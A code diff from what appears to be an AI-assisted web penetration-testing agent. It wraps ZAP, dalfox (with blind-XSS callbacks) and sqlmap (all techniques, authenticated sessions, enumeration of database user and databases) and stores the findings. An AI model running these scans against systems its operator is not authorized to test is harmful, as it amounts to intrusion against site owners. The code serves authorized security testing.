+        findings = [f for f in findings if f["severity"] in ("critical", "high", "medium", "low")]
+        self.recon.setdefault("zap", []).extend(findings)
+        # the note starts with a policy token so the report/ledger can render the
+        # exact state ("ZAP Executed — Passive Only / Safe Active / Thorough Active");
+        # speed is included for the methodology (turtle / normal / demon pacing).
+        _plabel = {"passive": "passive", "safe_active": "safe-active",
+                   "thorough_active": "thorough-active"}[policy]
+        if policy == "passive":
+            _dials = "speed=n/a; aggression=n/a"
+        else:
+            _dials = (f"speed={inp.get('speed') or getattr(self, 'zap_speed', 'normal')}; "
+                      f"aggression={inp.get('aggression') or getattr(self, 'zap_aggression', 'normal')}")
+        _degraded = f" [active scan degraded, passive alerts kept: {ascan_err}]" if ascan_err else ""
+        return ToolResult("zap", url, True,
+                          f"policy={policy}; {_dials}; {len(findings)} ZAP alert(s) "
+                          f"[{_plabel}] (from {len(raw)} raw){_degraded}", findings)
+
+    async def _run_dalfox(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        intensity = getattr(self, "intensity", "standard")
+        cmd = ["dalfox", "url", url, "--silence", "--format", "json"]
+        # deep/insane: hunt DOM XSS harder (deep DOM sink walk + DOM param mining).
+        if intensity in ("deep", "insane"):
+            cmd += ["--deep-domxss", "--mining-dom"]
+        # Blind XSS: when the operator published a native collaborator (BBH_OOB_BASE),
+        # feed dalfox a blind callback so a stored/blind XSS that fires later still
+        # proves itself out-of-band. No base configured -> no blind (never a dead flag).
+        import collaborator as _collab
+        if intensity in ("deep", "insane") and _collab.enabled():
+            cmd += ["-b", _collab.base()]
+        # Authenticated scanning: carry the session so dalfox reaches the post-login DOM.
+        for _k, _v in (self.session_headers or {}).items():
+            if str(_v).strip():
+                cmd += ["-H", f"{_k}: {_v}"]
+        timeout = {"standard": 240, "deep": 480, "insane": 720}.get(intensity, 240)
+        out, err = await self._cmd(cmd, timeout=timeout)
+        if err.startswith("__MISSING__"):
+            return ToolResult("dalfox", url, False, "", [], "dalfox not installed")
+        findings = []
+        for line in out.strip().split("\n"):
+            try:
+                findings.append(json.loads(line))
+            except Exception:
+                pass
+        return ToolResult("dalfox", url, True, f"{len(findings)} XSS signals", findings)
+
+    async def _run_sqlmap(self, inp: dict) -> ToolResult:
+        url = inp["url"]
+        data = inp.get("data", "")
+        intensity = (inp.get("intensity") or getattr(self, "intensity", "standard")).lower()
+        # Intensity scales sqlmap from a shallow poke to a full injection audit.
+        # standard L1R1 (fast); deep L3R2 + all techniques; insane L5R3 + all
+        # techniques + read-only proof enumeration (names the DBs/user the injection
+        # exposes — no writes, no data dumps). Timeout grows so heavy runs finish.
+        # sqlmap here is CORROBORATION — the native _sqli_db_metadata extractor already
+        # confirms the injection and pulls DBMS/user/db in seconds, so a 30-min-per-call
+        # insane budget only stalls the run (9 endpoints x 30min = a multi-hour tail that
+        # never reaches "complete"). Bound insane to 10 min/call: sqlmap still finds a real
+        # injection well inside that, and the run stays completable.
+        level, risk, timeout = {
+            "standard": (1, 1, 420), "deep": (3, 2, 420), "insane": (5, 3, 600),
+        }.get(intensity, (1, 1, 420))
+        cmd = ["sqlmap", "-u", url, "--batch", "--level", str(level), "--risk", str(risk),
+               "--flush-session", "--random-agent"]
+        # Authenticated scanning: carry the mission's session so sqlmap reaches the
+        # post-login surface (otherwise DVWA-style auth'd SQLi can never be confirmed).
+        _hdrs = self.session_headers or {}
+        _cookie = _hdrs.get("Cookie") or _hdrs.get("cookie")
+        if _cookie:
+            cmd += ["--cookie", _cookie]
+        for _hk, _hv in _hdrs.items():
+            if _hk.lower() == "cookie" or not str(_hv).strip():
+                continue
+            cmd += ["-H", f"{_hk}: {_hv}"]               # e.g. Authorization: Bearer ...
+        if intensity in ("deep", "insane"):
+            cmd += ["--technique", "BEUSTQ"]              # boolean/error/union/stacked/time/inline
+        if intensity == "insane":
+            # read-only proof: what the injection actually exposes. No --dump (no data theft).
+            cmd += ["--threads", "4", "--current-user", "--current-db", "--is-dba", "--dbs"]
+        if data:
+            cmd += ["--data", data]
+        settings = " ".join(cmd[3:])                       # everything after `sqlmap -u <url>`
+        out, err = await self._cmd(cmd, timeout=timeout)
+        if err.startswith("__MISSING__"):
+            return ToolResult("sqlmap", url, False, "", [], "sqlmap not installed")
+        vuln = "is vulnerable" in out or "sqlmap identified" in out
+        if not vuln:
+            # No confirmation → NOT a finding (truth-first). Severity-less data item so
+            # _auto_store drops it; the log tail stays for the operator/model to inspect.
+            return ToolResult("sqlmap", url, True, f"No SQLi confirmed [{intensity}]",
+                              [{"vulnerable": False, "log_tail": out[-800:], "settings": settings}])
+        # Confirmed → shape a proper finding with PARSED proof so it survives auto-store
+        # (previously the severity-less {vulnerable,log_tail} shape was silently dropped
+        # in deterministic/floor mode — sqlmap could confirm and the finding never landed).
+        proof = _parse_sqlmap_proof(out)
+        param = proof.get("parameter") or "a parameter"
+        finding = {
+            "severity": "high", "cwe": "CWE-89", "target": url,
+            "title": f"SQL injection in {param}",
+            "confidence": "confirmed", "tool": "sqlmap", "settings": f"sqlmap {settings}",
+            "evidence": proof["evidence_text"],
+            "request": (f"{url}" + (f"  --data {data}" if data else "")),
+            "reproduction_steps": [
+                f"Run: sqlmap -u '{url}'" + (f" --data '{data}'" if data else "")
+                + f" --batch --level {level} --risk {risk}"
+                + (" --technique BEUSTQ" if intensity != "standard" else ""),
+                "sqlmap re-confirms the injection point and back-end DBMS shown in the evidence.",
+            ],
+            "false_positive_check": ("sqlmap validates each payload against a baseline before reporting; "
+                                     "the named technique + DBMS fingerprint is the proof, not a single reflected string."),
+            "impact": ("An attacker can read (and potentially modify) database contents through this parameter, "
+                       "exposing credentials, tokens, and other users' data."),
+            "log_tail": out[-1200:],
+        }
+        return ToolResult("sqlmap", url, True, f"SQLi CONFIRMED in {param} [{intensity}]", [finding])
+
+    # ── PASSIVE advisory: playbook + storage ─────────────────────
+    async def _generate_playbook(self, inp: dict) -> ToolResult:
+        recon = dict(self.recon)
+        recon["urls"] = self.urls
+        # consolidate: a wide surface emits the same class once per host; group into
+        # the top actionable, prioritized leads so the operator isn't buried.
+        guide = guidance_mod.consolidate(guidance_mod.build_guidance(recon))
+        stats = guidance_mod.guidance_stats(guide)
+        # persist the playbook so the UI Playbooks tab can render it
+        if self.mission_id:
+            m = db.get_mission(self.mission_id)
+            ctx = (m or {}).get("context", {})
+            ctx["playbook"] = guide
+            ctx["playbook_stats"] = stats
+            db.update_mission(self.mission_id, context=ctx)
+        slim = [{"title": g["title"], "severity": g["severity"], "confidence": g["confidence"],
+                 "surface": g["surface"], "what": g["what_to_test"]} for g in guide[:25]]
+        return ToolResult("generate_playbook", self.recon.get("target", ""), True,
+                          f"{stats['total']} test playbooks generated", slim)
+
+    # Access-control / business-logic classes cannot be visually confirmed — a model may
+    # only mark them CONFIRMED with request/response evidence. Without it, demote to a lead.
+    _ORACLE_FAMILIES = ("idor", "bola", "bfla", "authz", "access-control", "access_control",
+                        "business_logic", "broken_access")
+
+    async def _store_finding(self, inp: dict) -> ToolResult:
+        fam = (inp.get("family") or "").lower()
+        conf = (inp.get("confidence") or "").lower()
+        if fam in self._ORACLE_FAMILIES and conf in ("confirmed", "", "high"):
+            has_evidence = bool(str(inp.get("evidence") or "").strip()) and bool(inp.get("reproduction_steps"))
+            if not has_evidence:
+                inp["confidence"] = "lead"
+                inp["analyst_notes"] = ((inp.get("analyst_notes") or "") +
+                                        " [demoted to lead: access-control/business-logic findings require captured "
+                                        "request/response evidence — confirm with confirm_idor or an http_diff oracle]").strip()
+        if self.mission_id:
+            # Dedup against what auto-store already recorded (shared fingerprint set from
+            # the agent). A proof-based finding auto-store already landed must not be
+            # written again by the model's store_finding — keeps AI additive, not doubling.
+            fps = getattr(self, "_stored_fps", None)
+            if fps is not None:
+                import memory as _mem
+                if _mem.finding_fp(inp) in fps:
+                    return ToolResult("store_finding", inp.get("target", ""), True,
+                                      "Finding already recorded (deduped)", [inp])
+            fid = db.add_finding(self.mission_id, dict(inp))
+            inp["id"] = fid
+            # attach any evidence captured for this target
+            evid = [e for e in db.get_exchanges(self.mission_id)
+                    if e.get("url") and e["url"].startswith(inp.get("target", "\0"))]
+            for e in evid[:3]:
+                db.add_exchange(self.mission_id, e, finding_id=fid)
+        return ToolResult("store_finding", inp.get("target", ""), True, "Finding stored", [inp])
+
+    # ── surface snapshot (for the UI Surface tab) ────────────────
+    def surface_inventory(self) -> dict:
+        inv = surface_mod.build_inventory(self.urls)
+        return {"inventory": inv, "stats": surface_mod.surface_stats(inv)}
